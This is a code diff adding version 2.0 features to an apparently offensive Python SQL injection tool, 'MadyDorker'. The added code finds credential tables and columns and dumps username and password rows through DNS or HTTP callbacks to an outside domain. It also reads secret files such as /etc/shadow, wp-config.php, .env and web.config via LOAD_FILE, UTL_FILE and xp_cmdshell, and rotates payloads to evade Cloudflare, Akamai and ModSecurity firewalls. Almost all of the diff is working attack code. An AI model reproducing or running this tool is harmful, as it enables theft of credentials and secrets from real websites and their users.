@@ -1,5 +1,5 @@
 """
-MadyDorker v7.0 — Out-of-Band (OOB) SQLi Exfiltration
+MadyDorker v7.7 — Out-of-Band (OOB) SQLi Exfiltration v2.0
 
 DNS and HTTP callback-based blind SQL injection when:
 - Boolean-based blind is too slow (1 bit per request)
@@ -12,6 +12,10 @@ Supports:
 - Multi-DBMS payloads (MySQL, MSSQL, PostgreSQL, Oracle)
 - Automatic OOB detection (tests if target can make outbound requests)
 - Data extraction via OOB channels (db version, tables, data)
+- v2.0: Full credential table dump chain (tables → columns → user:pass rows)
+- v2.0: File-read chain (LOAD_FILE MySQL, UTL_FILE Oracle)
+- v2.0: WAF-aware payload rotation
+- v2.0: Severity classification
 """
 
 import asyncio
@@ -56,6 +60,9 @@ class OOBResult:
     callbacks_received: int = 0
     payloads_sent: int = 0
     error: Optional[str] = None
+    severity: str = ""
+    creds_dumped: List[str] = field(default_factory=list)
+    files_read: List[str] = field(default_factory=list)
 
 
 # ═══════════════════════════════════════════════════════════════
@@ -534,6 +541,21 @@ class OOBInjector:
                     url, session, parameter, dbms,
                     callback_domain, callback_url, result,
                 )
+
+                # Phase 3 (v2.0): Credential dump chain
+                await self.dump_credentials(
+                    url, session, parameter, dbms, result.channel,
+                    callback_domain, callback_url, result,
+                )
+
+                # Phase 4 (v2.0): File read chain
+                await self.read_files(
+                    url, session, parameter, dbms, result.channel,
+                    callback_domain, callback_url, result,
+                )
+
+                # v2.0: Classify severity
+                result.severity = self.classify_severity(result)
                 break
 
         return result
@@ -756,3 +778,356 @@ class OOBInjector:
     def _gen_token() -> str:
         """Generate a unique token for callback identification."""
         return "".join(random.choices(string.ascii_lowercase + string.digits, k=12))
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: CREDENTIAL TABLE DUMP CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    # Step-by-step SQL expressions for credential extraction
+    _CRED_DUMP_EXPRS: Dict[str, Dict[str, str]] = {
+        "mysql": {
+            "user_tables": (
+                "(SELECT GROUP_CONCAT(table_name SEPARATOR ',') "
+                "FROM information_schema.tables "
+                "WHERE table_schema=DATABASE() AND "
+                "(table_name LIKE '%user%' OR table_name LIKE '%admin%' "
+                "OR table_name LIKE '%account%' OR table_name LIKE '%member%' "
+                "OR table_name LIKE '%login%' OR table_name LIKE '%auth%'))"
+            ),
+            "user_columns": (
+                "(SELECT GROUP_CONCAT(column_name SEPARATOR ',') "
+                "FROM information_schema.columns "
+                "WHERE table_schema=DATABASE() AND table_name='{table}' "
+                "AND (column_name LIKE '%user%' OR column_name LIKE '%pass%' "
+                "OR column_name LIKE '%email%' OR column_name LIKE '%name%' "
+                "OR column_name LIKE '%hash%' OR column_name LIKE '%pwd%'))"
+            ),
+            "dump_row": (
+                "(SELECT CONCAT({col1},'|',{col2}) FROM {table} LIMIT {offset},1)"
+            ),
+        },
+        "mssql": {
+            "user_tables": (
+                "(SELECT TOP 1 STRING_AGG(name,',') FROM sysobjects "
+                "WHERE xtype='U' AND (name LIKE '%user%' OR name LIKE '%admin%' "
+                "OR name LIKE '%account%' OR name LIKE '%login%'))"
+            ),
+            "user_columns": (
+                "(SELECT STRING_AGG(c.name,',') FROM syscolumns c "
+                "JOIN sysobjects o ON c.id=o.id WHERE o.name='{table}' "
+                "AND (c.name LIKE '%user%' OR c.name LIKE '%pass%' "
+                "OR c.name LIKE '%email%' OR c.name LIKE '%hash%'))"
+            ),
+            "dump_row": (
+                "(SELECT TOP 1 CONCAT({col1},'|',{col2}) FROM {table} "
+                "ORDER BY (SELECT NULL) OFFSET {offset} ROWS)"
+            ),
+        },
+        "postgresql": {
+            "user_tables": (
+                "(SELECT STRING_AGG(tablename,',') FROM pg_tables "
+                "WHERE schemaname='public' AND (tablename LIKE '%user%' "
+                "OR tablename LIKE '%admin%' OR tablename LIKE '%account%'))"
+            ),
+            "user_columns": (
+                "(SELECT STRING_AGG(column_name,',') "
+                "FROM information_schema.columns "
+                "WHERE table_name='{table}' AND table_schema='public' "
+                "AND (column_name LIKE '%user%' OR column_name LIKE '%pass%' "
+                "OR column_name LIKE '%email%' OR column_name LIKE '%hash%'))"
+            ),
+            "dump_row": (
+                "(SELECT CONCAT({col1},'|',{col2}) FROM {table} "
+                "LIMIT 1 OFFSET {offset})"
+            ),
+        },
+        "oracle": {
+            "user_tables": (
+                "(SELECT LISTAGG(table_name,',') WITHIN GROUP(ORDER BY table_name) "
+                "FROM user_tables WHERE (table_name LIKE '%USER%' "
+                "OR table_name LIKE '%ADMIN%' OR table_name LIKE '%ACCOUNT%') "
+                "AND ROWNUM<=5)"
+            ),
+            "user_columns": (
+                "(SELECT LISTAGG(column_name,',') WITHIN GROUP(ORDER BY column_name) "
+                "FROM user_tab_columns WHERE table_name=UPPER('{table}') "
+                "AND (column_name LIKE '%USER%' OR column_name LIKE '%PASS%' "
+                "OR column_name LIKE '%EMAIL%' OR column_name LIKE '%HASH%'))"
+            ),
+            "dump_row": (
+                "(SELECT {col1}||'|'||{col2} FROM {table} "
+                "WHERE ROWNUM=1 OFFSET {offset})"
+            ),
+        },
+    }
+
+    async def dump_credentials(
+        self,
+        url: str,
+        session: aiohttp.ClientSession,
+        parameter: str,
+        dbms: str,
+        channel: str,
+        callback_domain: str,
+        callback_url: str,
+        result: OOBResult,
+        max_rows: int = 5,
+    ):
+        """Full credential dump chain: discover user tables → columns → extract rows.
+
+        Flow:
+        1. Find tables with user/admin/account in the name
+        2. Find credential columns (user*, pass*, email*, hash*)
+        3. Extract rows via OOB (up to max_rows)
+        """
+        exprs = self._CRED_DUMP_EXPRS.get(dbms)
+        if not exprs:
+            return
+
+        templates = self._get_templates(dbms, channel, callback_domain, callback_url)
+        if not templates:
+            return
+
+        # Step 1: Find user tables
+        token = self._gen_token()
+        tables_raw = await self._oob_extract_value(
+            url, session, parameter, exprs["user_tables"],
+            templates, token, callback_domain, callback_url,
+        )
+        if not tables_raw:
+            return
+
+        tables = [t.strip() for t in tables_raw.split(",") if t.strip()][:3]
+        if not tables:
+            return
+
+        logger.info(f"[OOB] Credential tables found: {tables}")
+
+        for table in tables:
+            # Step 2: Find credential columns
+            col_expr = exprs["user_columns"].replace("{table}", table)
+            token = self._gen_token()
+            cols_raw = await self._oob_extract_value(
+                url, session, parameter, col_expr,
+                templates, token, callback_domain, callback_url,
+            )
+            if not cols_raw:
+                continue
+
+            cols = [c.strip() for c in cols_raw.split(",") if c.strip()]
+            if len(cols) < 2:
+                continue
+
+            # Pick best username and password columns
+            user_col = next((c for c in cols if any(
+                k in c.lower() for k in ("user", "name", "email", "login")
+            )), cols[0])
+            pass_col = next((c for c in cols if any(
+                k in c.lower() for k in ("pass", "pwd", "hash", "secret")
+            )), cols[1] if len(cols) > 1 else cols[0])
+
+            # Step 3: Extract rows
+            for offset in range(max_rows):
+                row_expr = exprs["dump_row"].format(
+                    col1=user_col, col2=pass_col, table=table, offset=offset,
+                )
+                token = self._gen_token()
+                row_data = await self._oob_extract_value(
+                    url, session, parameter, row_expr,
+                    templates, token, callback_domain, callback_url,
+                )
+                if row_data:
+                    result.creds_dumped.append(f"{table}: {row_data}")
+                    result.callbacks_received += 1
+                    self.stats["data_extracted"] += 1
+                    self.stats["callbacks_received"] += 1
+                    logger.info(f"[OOB] Credential dumped: {table} → {row_data[:50]}")
+                else:
+                    break  # No more rows
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: FILE-READ CHAIN
+    # ═══════════════════════════════════════════════════════════════
+
+    _FILE_READ_EXPRS: Dict[str, Dict[str, str]] = {
+        "mysql": {
+            "/etc/passwd": "LOAD_FILE('/etc/passwd')",
+            "/etc/shadow": "LOAD_FILE('/etc/shadow')",
+            "/etc/hostname": "LOAD_FILE('/etc/hostname')",
+            "my.cnf": "LOAD_FILE('/etc/mysql/my.cnf')",
+            "wp-config": "LOAD_FILE('/var/www/html/wp-config.php')",
+            ".env": "LOAD_FILE(CONCAT(@@basedir,'/../.env'))",
+        },
+        "oracle": {
+            "/etc/passwd": "UTL_FILE.GET_LINE(UTL_FILE.FOPEN('/etc','passwd','R'),1)",
+            "listener.ora": "UTL_FILE.GET_LINE(UTL_FILE.FOPEN('$ORACLE_HOME/network/admin','listener.ora','R'),1)",
+        },
+        "mssql": {
+            "hosts": "master..xp_cmdshell('type C:\\Windows\\System32\\drivers\\etc\\hosts')",
+            "web.config": "master..xp_cmdshell('type C:\\inetpub\\wwwroot\\web.config')",
+        },
+    }
+
+    async def read_files(
+        self,
+        url: str,
+        session: aiohttp.ClientSession,
+        parameter: str,
+        dbms: str,
+        channel: str,
+        callback_domain: str,
+        callback_url: str,
+        result: OOBResult,
+    ):
+        """Attempt to read system files via OOB SQL injection.
+
+        Uses LOAD_FILE (MySQL), UTL_FILE (Oracle), xp_cmdshell (MSSQL).
+        """
+        file_exprs = self._FILE_READ_EXPRS.get(dbms, {})
+        if not file_exprs:
+            return
+
+        templates = self._get_templates(dbms, channel, callback_domain, callback_url)
+        if not templates:
+            return
+
+        for fname, expr in file_exprs.items():
+            token = self._gen_token()
+            content = await self._oob_extract_value(
+                url, session, parameter, expr,
+                templates, token, callback_domain, callback_url,
+            )
+            if content:
+                result.files_read.append(f"{fname}: {content[:100]}")
+                result.callbacks_received += 1
+                self.stats["data_extracted"] += 1
+                logger.info(f"[OOB] File read: {fname} → {content[:50]}")
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: WAF-AWARE PAYLOAD ROTATION
+    # ═══════════════════════════════════════════════════════════════
+
+    _WAF_EVASION_TRANSFORMS = [
+        # No evasion (default)
+        lambda p: p,
+        # Comment insertion (MySQL/MSSQL)
+        lambda p: p.replace(" ", "/**/"),
+        # Case randomization
+        lambda p: "".join(
+            c.upper() if i % 2 == 0 else c.lower()
+            for i, c in enumerate(p)
+        ),
+        # Double URL-encode special chars
+        lambda p: p.replace("'", "%2527").replace(" ", "%2520"),
+        # Inline comment with version (MySQL)
+        lambda p: p.replace("SELECT", "/*!50000SELECT*/").replace("UNION", "/*!50000UNION*/"),
+        # Tab instead of space
+        lambda p: p.replace(" ", "\t"),
+    ]
+
+    def get_waf_rotated_payloads(
+        self, base_payloads: list, waf_name: str = "",
+    ) -> list:
+        """Apply WAF evasion transforms to base payloads.
+
+        Rotates through transforms to generate multiple variants
+        of each payload for WAF bypass.
+        """
+        # Select transforms based on WAF
+        waf = (waf_name or "").lower()
+        if "cloudflare" in waf or "akamai" in waf:
+            transforms = self._WAF_EVASION_TRANSFORMS[1:5]  # Heavy evasion
+        elif "modsecurity" in waf or "mod_security" in waf:
+            transforms = self._WAF_EVASION_TRANSFORMS[1:4]
+        else:
+            transforms = self._WAF_EVASION_TRANSFORMS[:3]
+
+        rotated = []
+        for payload in base_payloads:
+            for transform in transforms:
+                try:
+                    rotated.append(transform(payload))
+                except Exception:
+                    rotated.append(payload)
+        return rotated
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SEVERITY CLASSIFICATION
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'OOBResult') -> str:
+        """Classify OOB SQLi severity based on data extracted."""
+        if result.creds_dumped:
+            return "critical"
+        if result.files_read:
+            return "critical"
+        if result.extraction:
+            # Check if any extracted data is high-value
+            for key, val in result.extraction.items():
+                if key in ("tables", "user", "database"):
+                    return "critical"
+            return "high"
+        if result.vulnerable:
+            return "high"
+        return "medium"
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: HELPERS
+    # ═══════════════════════════════════════════════════════════════
+
+    def _get_templates(
+        self, dbms: str, channel: str,
+        callback_domain: str, callback_url: str,
+    ) -> list:
+        """Get payload templates for the given DBMS and channel."""
+        if channel == "dns" and callback_domain:
+            return {
+                "mysql": MYSQL_OOB_DNS,
+                "mssql": MSSQL_OOB_DNS,
+                "postgresql": PGSQL_OOB_DNS,
+                "oracle": ORACLE_OOB_DNS,
+            }.get(dbms, [])
+        else:
+            return {
+                "mysql": MYSQL_OOB_HTTP,
+                "mssql": MSSQL_OOB_HTTP,
+                "postgresql": PGSQL_OOB_HTTP,
+                "oracle": ORACLE_OOB_HTTP,
+            }.get(dbms, [])
+
+    async def _oob_extract_value(
+        self,
+        url: str,
+        session: aiohttp.ClientSession,
+        parameter: str,
+        data_expr: str,
+        templates: list,
+        token: str,
+        callback_domain: str,
+        callback_url: str,
+    ) -> Optional[str]:
+        """Send OOB payload with data expression, wait for callback, return extracted value."""
+        for tpl in templates[:2]:
+            payload = tpl.format(
+                data_expr=data_expr,
+                token=token,
+                callback_domain=callback_domain or "",
+                callback_url=callback_url or "",
+            )
+            test_url = self._inject_payload(url, parameter, payload)
+            if not test_url:
+                continue
+            try:
+                async with session.get(
+                    test_url, ssl=False, allow_redirects=True,
+                    timeout=aiohttp.ClientTimeout(total=10),
+                ) as resp:
+                    await resp.read()
+            except Exception:
+                pass
+
+        callback = await self._wait_callback(token)
+        if callback and callback.data:
+            return callback.data
+        return None
